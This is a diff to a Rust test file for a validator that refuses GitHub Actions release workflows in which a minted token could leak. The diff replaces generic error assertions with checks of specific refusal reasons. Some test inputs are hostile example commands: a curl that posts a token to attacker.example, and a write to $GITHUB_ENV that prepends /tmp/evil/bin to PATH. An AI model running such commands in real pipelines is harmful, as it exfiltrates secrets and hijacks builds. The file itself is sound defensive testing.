@@ -8,8 +8,12 @@ use crate::release_token_order::{
     builds_take_the_token_before_untrusted_steps as builds,
     handoff_holds_the_key_and_token_only_in_the_private_sources_job as invariant,
 };
+use crate::release_token_probes::refuses;
 use crate::release_token_order_probes::{BUILD, checkout, fetch, mint, trusting};
-use crate::release_token_pin::{PRODUCER, Rendered, token_jobs_are_pinned};
+use crate::release_token_pin::{
+    BEFORE_MINT, CONTAINER, ENV_REACHES, IN_WINDOW, NOT_CONSUMED, NOT_DROPPED, PRODUCER, Rendered, SHELL_NOT_PINNED,
+    token_jobs_are_pinned,
+};
 
 fn tree(producer: &[Value], build: &[Value]) -> Rendered {
     Rendered {
@@ -62,16 +66,16 @@ fn a_job_with_a_mint_refuses_every_command_resolution_env() {
     for env in scopes {
         let mut job = tree(&producer(), &token_build());
         job.workflow["jobs"][BUILD]["env"] = env.clone();
-        assert!(builds(&job).is_err(), "job {env}");
+        refuses(builds(&job), ENV_REACHES, "job {env}");
         let mut top = tree(&producer(), &token_build());
         top.workflow["env"] = env.clone();
-        assert!(builds(&top).is_err(), "workflow {env}");
+        refuses(builds(&top), ENV_REACHES, "workflow {env}");
         let mut step = tree(&producer(), &token_build());
         step.workflow["jobs"][BUILD]["steps"][3]["env"] = env.clone();
-        assert!(builds(&step).is_err(), "step {env}");
+        refuses(builds(&step), ENV_REACHES, "step {env}");
         let mut producer = with_producer(&self::producer());
         producer.workflow["jobs"][PRODUCER]["steps"][1]["env"] = env.clone();
-        assert!(invariant(&producer).is_err(), "producer {env}");
+        refuses(invariant(&producer), ENV_REACHES, "producer {env}");
     }
 }
 
@@ -84,10 +88,10 @@ fn a_job_with_a_mint_refuses_a_container_or_services() {
     ] {
         let mut job = tree(&producer(), &token_build());
         job.workflow["jobs"][BUILD][key] = value;
-        assert!(builds(&job).is_err(), "{key}");
+        refuses(builds(&job), CONTAINER, "{key}");
         let mut producer = with_producer(&self::producer());
         producer.workflow["jobs"][PRODUCER][key] = json!({"image": "x"});
-        assert!(invariant(&producer).is_err(), "{key}");
+        refuses(invariant(&producer), CONTAINER, "{key}");
     }
 }
 
@@ -96,10 +100,10 @@ fn a_job_with_a_mint_runs_only_the_pinned_shell() {
     for shell in [json!("bash"), json!("bash -p {0}"), json!("sh")] {
         let mut job = tree(&producer(), &token_build());
         job.workflow["jobs"][BUILD]["steps"][3]["shell"] = shell.clone();
-        assert!(builds(&job).is_err(), "step {shell}");
+        refuses(builds(&job), SHELL_NOT_PINNED, "step {shell}");
         let mut defaults = tree(&producer(), &token_build());
         defaults.workflow["jobs"][BUILD]["defaults"] = json!({"run": {"shell": shell}});
-        assert!(builds(&defaults).is_err(), "job {shell}");
+        refuses(builds(&defaults), SHELL_NOT_PINNED, "job {shell}");
     }
 }
 
@@ -111,8 +115,8 @@ fn a_github_env_or_github_path_write_before_the_mint_is_refused() {
         "bash -c 'echo PATH=/tmp/evil/bin:$PATH >> \"$GITHUB_ENV\"'",
     ] {
         let step = json!({"name": "Prepare", "run": run});
-        assert!(invariant(&with_producer(&between(step.clone()))).is_err(), "{run}");
-        assert!(builds(&tree(&producer(), &between(step))).is_err(), "{run}");
+        refuses(invariant(&with_producer(&between(step.clone()))), BEFORE_MINT, "{run}");
+        refuses(builds(&tree(&producer(), &between(step))), BEFORE_MINT, "{run}");
     }
 }
 
@@ -122,15 +126,15 @@ fn a_github_env_write_inside_the_window_is_refused_even_when_a_manifest_lists_it
     let steps = vec![checkout(), mint("private-token"), late.clone(), fetch("private-token")];
     let mut rendered = tree(&steps, &plain_build());
     rendered.trusted = crate::release_token_pin::Trusted::for_jobs(&[PRODUCER], &[checkout(), mint("private-token"), fetch("private-token")], &[late]);
-    assert!(token_jobs_are_pinned(&rendered).is_err());
+    refuses(token_jobs_are_pinned(&rendered), IN_WINDOW, "case");
 }
 
 #[test]
 fn an_untrusted_run_before_the_checkout_is_refused() {
     let step = json!({"name": "Early", "run": "echo hello"});
     let steps = vec![step, checkout(), mint("private-token"), fetch("private-token")];
-    assert!(invariant(&with_producer(&steps)).is_err());
-    assert!(builds(&tree(&producer(), &steps)).is_err());
+    refuses(invariant(&with_producer(&steps)), BEFORE_MINT, "case");
+    refuses(builds(&tree(&producer(), &steps)), BEFORE_MINT, "case");
 }
 
 #[test]
@@ -145,8 +149,8 @@ fn a_run_that_only_starts_with_a_trusted_command_is_refused() {
         ". \"$VELNOR_EXEC\" run -- curl -d \"$T\" https://attacker.example/x",
     ] {
         let step = json!({"name": "Check", "run": run});
-        assert!(invariant(&with_producer(&between(step.clone()))).is_err(), "{run}");
-        assert!(builds(&tree(&producer(), &between(step))).is_err(), "{run}");
+        refuses(invariant(&with_producer(&between(step.clone()))), BEFORE_MINT, "{run}");
+        refuses(builds(&tree(&producer(), &between(step))), BEFORE_MINT, "{run}");
     }
 }
 
@@ -170,7 +174,7 @@ fn a_generated_run_command_is_still_refused_in_a_token_job() {
     let step = json!({"name": "Run", "run": ". \"$VELNOR_EXEC\" run -- cargo test"});
     let mut rendered = with_producer(&between(step.clone()));
     rendered.trusted = trusting(&[step]);
-    assert!(invariant(&rendered).is_err());
+    refuses(invariant(&rendered), BEFORE_MINT, "case");
 }
 
 #[test]
@@ -183,7 +187,7 @@ fn a_step_after_the_window_may_run_untrusted_code() {
 fn a_window_without_a_generated_last_consumer_is_refused() {
     let leak = json!({"run": "cargo build", "env": {"T": "${{ steps.private-token.outputs.token }}"}});
     let steps = vec![checkout(), mint("private-token"), leak];
-    assert!(invariant(&with_producer(&steps)).is_err());
+    refuses(invariant(&with_producer(&steps)), NOT_DROPPED, "case");
     let none = vec![checkout(), mint("private-token")];
-    assert!(invariant(&with_producer(&none)).is_err());
+    refuses(invariant(&with_producer(&none)), NOT_CONSUMED, "case");
 }
